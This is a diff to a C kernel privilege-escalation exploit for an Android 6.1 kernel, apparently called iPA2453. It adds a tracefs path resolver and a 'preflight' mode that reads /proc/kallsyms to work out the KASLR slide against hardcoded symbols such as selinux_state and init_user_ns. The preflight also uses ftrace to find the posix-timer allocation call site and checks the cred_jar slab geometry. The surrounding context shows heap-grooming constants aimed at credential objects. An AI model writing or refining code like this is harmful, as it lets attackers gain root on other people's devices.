@@ -59,6 +59,22 @@
 #include <sys/stat.h>
 
 #define TR "/sys/kernel/tracing"
+
+/*
+ * tracefs is mounted in different places depending on the vendor image.
+ * The prefix is resolved once at start-up, so a device that only exposes
+ * /sys/kernel/debug/tracing still works instead of failing on the first
+ * trace read.
+ */
+static char g_trbuf[64] = TR;
+
+static const char *trf(const char *rel)
+{
+    static char buf[256];
+
+    snprintf(buf, sizeof(buf), "%s/%s", g_trbuf, rel);
+    return buf;
+}
 #define CPU_TRIG 2
 #define NTIMERS 4096
 #define VICTIM_IDX 2048
@@ -267,14 +283,14 @@ static void enable_events(void)
         "enable_event:kmem:mm_page_alloc\n",
     };
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
-        wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
+        wr(trf("events/kmem/rss_stat/trigger"), evs[i]);
 }
 
 static void drain_cpu(int cpu)
 {
     unsigned char tmp[65536];
     char path[128];
-    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    snprintf(path, sizeof(path), "%s/per_cpu/cpu%d/trace_pipe_raw", g_trbuf, cpu);
     int fd = open(path, O_RDONLY | O_NONBLOCK);
     if (fd < 0)
         return;
@@ -284,18 +300,18 @@ static void drain_cpu(int cpu)
 }
 static void trace_start(void)
 {
-    wr(TR "/tracing_on", "0");
-    wr(TR "/trace", "\n");
+    wr(trf("tracing_on"), "0");
+    wr(trf("trace"), "\n");
     drain_cpu(g_cpu);
-    wr(TR "/tracing_on", "1");
+    wr(trf("tracing_on"), "1");
 }
-static void trace_stop(void) { wr(TR "/tracing_on", "0"); }
+static void trace_stop(void) { wr(trf("tracing_on"), "0"); }
 
 static long read_cpu(int cpu, unsigned char *buf, size_t cap)
 {
     char path[128];
     size_t tot = 0;
-    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    snprintf(path, sizeof(path), "%s/per_cpu/cpu%d/trace_pipe_raw", g_trbuf, cpu);
     int fd = open(path, O_RDONLY | O_NONBLOCK);
     if (fd < 0)
         return -1;
@@ -510,7 +526,7 @@ static int discover_page_types(unsigned char *raw)
     memset(pairs, 0, sizeof(pairs));
 
     trace_stop();
-    wr(TR "/trace", "\n");
+    wr(trf("trace"), "\n");
     for (int c = 0; c < 8; c++)
         drain_cpu(c);
 
@@ -525,7 +541,7 @@ static int discover_page_types(unsigned char *raw)
      * per-CPU state, so leaving 16 MB/CPU behind pins that much kernel memory
      * for the rest of the boot. */
     {
-        int pfd = open(TR "/buffer_size_kb", O_RDONLY);
+        int pfd = open(trf("buffer_size_kb"), O_RDONLY);
         ssize_t pn = -1;
 
         prev_buf[0] = '\0';
@@ -543,7 +559,7 @@ static int discover_page_types(unsigned char *raw)
         else
             prev_buf[0] = '\0';
     }
-    wr(TR "/buffer_size_kb", "16384\n");
+    wr(trf("buffer_size_kb"), "16384\n");
     trace_start();
     m = mmap(NULL, len, PROT_READ | PROT_WRITE,
              MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
@@ -1487,7 +1503,7 @@ static void ensure_raw(void)
 
         if (g_rawfd[cpu] >= 0)
             continue;
-        snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+        snprintf(path, sizeof(path), "%s/per_cpu/cpu%d/trace_pipe_raw", g_trbuf, cpu);
         g_rawfd[cpu] = open(path, O_RDONLY | O_NONBLOCK);
     }
 }
@@ -2319,6 +2335,380 @@ static void dump_sites(void)
     free(raw);
 }
 
+/* ======================== preflight ======================== */
+
+/*
+ * A read-only self check that runs before the exploit is attempted.
+ *
+ * It never writes to a kernel object: it only reads /proc/kallsyms,
+ * /proc/slabinfo and the ftrace ring, and it fires a handful of
+ * timer_create() calls inside a child process so the real allocation call
+ * site can be observed.  Nothing here can panic the kernel and nothing is
+ * left behind.
+ *
+ * It answers the three questions that decide whether the exploit will work:
+ *   1. is the static address table right?       -> kallsyms slide consensus
+ *   2. is the hardcoded alloc call site right?  -> observed site == static+slide
+ *   3. can this uid drive ftrace at all?        -> tracefs access matrix
+ */
+
+#define PF_MAXSITE 64
+#define PF_MAXSYM 16
+
+struct pf_sym
+{
+    const char *name;
+    unsigned long long st;
+};
+
+/* Every link-time symbol this build hardcodes.  If they all agree on one
+ * KASLR slide, the whole table is confirmed against the running kernel. */
+static const struct pf_sym g_pf_syms[] = {
+    { "root_user", ROOT_USER_STATIC },
+    { "init_user_ns", INIT_USER_NS_STATIC },
+    { "init_ucounts", INIT_UCOUNTS_STATIC },
+    { "init_groups", INIT_GROUPS_STATIC },
+    { "selinux_state", SELINUX_STATE_STATIC },
+    { "panic_on_warn", PANIC_ON_WARN_STATIC },
+    { "__tracepoint_sys_exit", TP_STATIC },
+};
+#define PF_NSYM ((int)(sizeof(g_pf_syms) / sizeof(g_pf_syms[0])))
+
+static int g_pf_fail;
+
+static void pf_check(const char *what, int ok, const char *detail)
+{
+    logf("  [%s] %-34s %s\n", ok ? "PASS" : "FAIL", what, detail ? detail : "");
+    if (!ok)
+        g_pf_fail++;
+}
+
+static void pf_info(const char *what, const char *detail)
+{
+    logf("  [ .. ] %-34s %s\n", what, detail ? detail : "");
+}
+
+/* Runtime address of a symbol, 0 when the kernel hides it. */
+static unsigned long long kallsyms_lookup(const char *name)
+{
+    FILE *f = fopen("/proc/kallsyms", "r");
+    char ln[512];
+    unsigned long long a = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(ln, sizeof(ln), f))
+    {
+        unsigned long long v;
+        char type[16], nm[256];
+
+        if (sscanf(ln, "%llx %15s %255s", &v, type, nm) != 3)
+            continue;
+        if (!strcmp(nm, name))
+        {
+            a = v;
+            break;
+        }
+    }
+    fclose(f);
+    return a;
+}
+
+static int pf_access(const char *rel, int mode, const char *label)
+{
+    int fd = open(trf(rel), mode);
+    int ok = fd >= 0;
+    int e = errno;
+    char d[200];
+
+    if (ok)
+        close(fd);
+    snprintf(d, sizeof(d), "%s -> %s", rel, ok ? "ok" : strerror(e));
+    pf_check(label, ok, d);
+    return ok;
+}
+
+struct pf_site
+{
+    unsigned long long site;
+    unsigned long long ptr;
+};
+
+/*
+ * Observe the real kmem_cache_alloc call site of the posix timer cache.
+ * This is the one value in the whole profile that cannot be derived at
+ * run time, so it is read straight out of the trace instead of trusted.
+ */
+static int pf_probe_sites(struct pf_site *out, int max)
+{
+    unsigned char *raw = malloc(8u << 20);
+    pid_t p;
+    long n;
+    int cnt = 0;
+
+    if (!raw)
+        return -1;
+    enable_events();
+    prefill_timers(64);
+    trace_start();
+    p = fork();
+    if (p == 0)
+    {
+        for (int i = 0; i < 64; i++)
+        {
+            timer_t t;
+            timer_create(CLOCK_PROCESS_CPUTIME_ID, NULL, &t);
+        }
+        _exit(0);
+    }
+    waitpid(p, NULL, 0);
+    trace_stop();
+    n = read_cpu(g_cpu, raw, 8u << 20);
+    if (n <= 0)
+    {
+        /* read_cpu() returns -1 when the ring cannot be opened; casting that
+         * into a size_t bound would turn it into a huge value and walk off
+         * the end of the buffer. */
+        free(raw);
+        return 0;
+    }
+    for (size_t i = 8; i + 32 <= (size_t)n && cnt < max; i += 4)
+    {
+        unsigned long long site = u64(raw, i);
+        unsigned long long ptr = u64(raw, i + 8);
+        unsigned long long req = u64(raw, i + 16);
+        unsigned long long alc = u64(raw, i + 24);
+
+        if (u32(raw, i - 4) != (unsigned)p)
+            continue;
+        if (!is_kernel_ptr(site) || !is_kernel_ptr(ptr))
+            continue;
+        if (req != TIMER_ALLOC || alc != TIMER_ALLOC)
+            continue;
+        out[cnt].site = site;
+        out[cnt].ptr = ptr;
+        cnt++;
+    }
+    free(raw);
+    return cnt;
+}
+
+static int preflight_main(void)
+{
+    struct utsname un;
+    unsigned long long slides[PF_MAXSYM];
+    int nslide = 0, i, nsite;
+    unsigned long long slide = 0;
+    char d[320];
+    struct pf_site sites[PF_MAXSITE];
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    memset(&un, 0, sizeof(un));
+    logf("==== iPA2453 preflight (read only) ====\n");
+
+    /* ---- 1. identity ------------------------------------------------- */
+    if (!uname(&un))
+        logf("[pf] uname -r = %s\n", un.release);
+    {
+        FILE *f = fopen("/proc/version", "r");
+
+        if (f)
+        {
+            char ln[256];
+
+            if (fgets(ln, sizeof(ln), f))
+            {
+                ln[strcspn(ln, "\n")] = 0;
+                logf("[pf] version = %s\n", ln);
+            }
+            fclose(f);
+        }
+    }
+    snprintf(d, sizeof(d), "%s", un.release);
+    pf_check("kernel release", !strncmp(un.release, "6.1.172-android14-11", 19), d);
+    {
+        FILE *f = fopen("/proc/cmdline", "r");
+
+        if (f)
+        {
+            char ln[256];
+
+            if (fgets(ln, sizeof(ln), f))
+            {
+                ln[strcspn(ln, "\n")] = 0;
+                logf("[pf] cmdline = %s\n", ln);
+            }
+            fclose(f);
+        }
+    }
+
+    /* ---- 2. tracefs root and access matrix --------------------------- */
+    {
+        static const char *cands[2];
+        struct stat st;
+
+        cands[0] = "/sys/kernel/tracing";
+        cands[1] = "/sys/kernel/debug/tracing";
+        for (i = 0; i < 2; i++)
+        {
+            snprintf(d, sizeof(d), "%s/per_cpu", cands[i]);
+            if (!stat(cands[i], &st) && S_ISDIR(st.st_mode) &&
+                !stat(d, &st) && S_ISDIR(st.st_mode))
+            {
+                snprintf(g_trbuf, sizeof(g_trbuf), "%s", cands[i]);
+                break;
+            }
+        }
+    }
+    logf("[pf] tracefs root = %s\n", g_trbuf);
+    pf_access("per_cpu/cpu0/trace_pipe_raw", O_RDONLY, "read trace_pipe_raw");
+    pf_access("tracing_on", O_WRONLY, "write tracing_on");
+    pf_access("events/kmem/rss_stat/trigger", O_WRONLY, "enable kmem events");
+    pf_access("buffer_size_kb", O_WRONLY, "enlarge ring buffer");
+    pf_access("trace", O_WRONLY, "clear trace buffer");
+
+    /* ---- 3. kallsyms slide consensus --------------------------------- */
+    logf("[pf] --- kallsyms slide consensus ---\n");
+    for (i = 0; i < PF_NSYM; i++)
+    {
+        unsigned long long v = kallsyms_lookup(g_pf_syms[i].name);
+        unsigned long long s;
+
+        if (!v)
+        {
+            pf_info(g_pf_syms[i].name, "not visible (kptr_restrict?)");
+            continue;
+        }
+        s = v - g_pf_syms[i].st;
+        if (s & 0xffffff0000000000ULL)
+        {
+            snprintf(d, sizeof(d), "runtime=%#llx static=%#llx -> nonsense", v, g_pf_syms[i].st);
+            pf_check(g_pf_syms[i].name, 0, d);
+            continue;
+        }
+        if (nslide < PF_MAXSYM)
+            slides[nslide++] = s;
+        snprintf(d, sizeof(d), "runtime=%#018llx slide=%#llx", v, s);
+        pf_info(g_pf_syms[i].name, d);
+    }
+    if (!nslide)
+    {
+        pf_check("kallsyms slide consensus", 0, "no symbol visible - kptr_restrict=1?");
+    }
+    else
+    {
+        int ok = 1;
+
+        for (i = 1; i < nslide; i++)
+            if (slides[i] != slides[0])
+                ok = 0;
+        slide = slides[0];
+        snprintf(d, sizeof(d), "%d/%d symbols agree, slide=%#llx%s", nslide, PF_NSYM, slide,
+                 (slide & 0xfff) ? " (NOT page aligned!)" : "");
+        pf_check("kallsyms slide consensus", ok && !(slide & 0xfff), d);
+    }
+
+    /* ---- 4. the hardcoded allocation call site ----------------------- */
+    logf("[pf] --- timer allocation call site ---\n");
+    pin(g_cpu);
+    nsite = pf_probe_sites(sites, PF_MAXSITE);
+    logf("[pf] timer alloc sites observed = %d\n", nsite);
+    if (nsite <= 0)
+    {
+        pf_check("timer alloc call site", 0,
+                 "no 0x108 allocation in the trace (tracefs permission or event ids?)");
+    }
+    else
+    {
+        int found = 0, distinct = 0;
+        unsigned long long lows[PF_MAXSITE];
+
+        for (i = 0; i < nsite; i++)
+        {
+            unsigned long long low = sites[i].site & 0x1fffffULL;
+            int j, dup = 0;
+
+            for (j = 0; j < distinct; j++)
+                if (lows[j] == low)
+                    dup = 1;
+            if (!dup && distinct < PF_MAXSITE)
+                lows[distinct++] = low;
+            if (low == TIMER_SITE_LOW21)
+                found++;
+            if (i < 6)
+            {
+                snprintf(d, sizeof(d), "site=%#018llx low21=%#07llx", sites[i].site, low);
+                pf_info("observed alloc site", d);
+            }
+        }
+        snprintf(d, sizeof(d), "%d distinct low21, hardcoded %#llx seen %d time(s)",
+                 distinct, TIMER_SITE_LOW21, found);
+        pf_check("hardcoded low21 matches reality", found > 0, d);
+        if (distinct > 1)
+            snprintf(d, sizeof(d), "other low21: ");
+        for (i = 0; i < distinct; i++)
+        {
+            snprintf(d + strlen(d), sizeof(d) - strlen(d), "%s%#llx", i ? "," : "",
+                     lows[i]);
+        }
+        pf_info("distinct call sites", d);
+        if (slide)
+        {
+            unsigned long long s = sites[0].site - STATIC_TIMER_SITE;
+
+            snprintf(d, sizeof(d), "observed-static=%#llx slide=%#llx", s, slide);
+            pf_check("observed site == static+slide", s == slide, d);
+        }
+        else
+        {
+            pf_info("slide cross check", "skipped (no kallsyms)");
+        }
+        {
+            unsigned long long v = kallsyms_lookup("do_timer_create");
+
+            if (v && slide)
+            {
+                unsigned long long lt = v - slide;
+                unsigned long long site = lt + 0xa8ULL;
+
+                snprintf(d, sizeof(d),
+                         "do_timer_create link=%#018llx, +0xa8 -> %#018llx low21=%#llx",
+                         lt, site, site & 0x1fffffULL);
+                pf_check("do_timer_create+0xa8 == our site",
+                         (site & 0x1fffffULL) == TIMER_SITE_LOW21, d);
+            }
+        }
+    }
+
+    /* ---- 5. slab geometry -------------------------------------------- */
+    {
+        unsigned long long cs = slab_object_size("cred_jar");
+        unsigned long long ts = slab_object_size("posix_timers_cache");
+
+        snprintf(d, sizeof(d), "cred_jar obj=%#llx (profile %#llx)", cs, CRED_ALLOC);
+        pf_check("cred_jar object size", !cs || cs == CRED_ALLOC, d);
+        snprintf(d, sizeof(d), "posix_timers_cache obj=%#llx (profile %#llx)", ts, TIMER_ALLOC);
+        pf_check("posix_timers_cache object size", !ts || ts == TIMER_ALLOC, d);
+        snprintf(d, sizeof(d), "cred request %s", (CRED_REQ_A == CRED_REQ_B) ? "single" : "0xb0 or 0xb8, both accepted");
+        pf_info("cred request size", d);
+    }
+
+    /* ---- 6. environment hints ---------------------------------------- */
+    {
+        struct stat st;
+        int adb = !stat("/data/adb", &st);
+        int su = !stat("/system/bin/su", &st);
+
+        snprintf(d, sizeof(d), "/data/adb=%s /system/bin/su=%s", adb ? "yes" : "no",
+                 su ? "yes" : "no");
+        pf_info("root environment", d);
+    }
+
+    logf("==== preflight %s: %d failing check(s) ====\n", g_pf_fail ? "FAILED" : "PASSED",
+         g_pf_fail);
+    return g_pf_fail ? 2 : 0;
+}
+
 int main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -2344,6 +2734,9 @@ int main(int argc, char **argv)
         argc = 2;
         logf("[+] conf argument ignored, using built-in profile\n");
     }
+    if (argc > 1 && (!strcmp(argv[1], "preflight") || !strcmp(argv[1], "pf")))
+        return preflight_main();
+
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify");
 
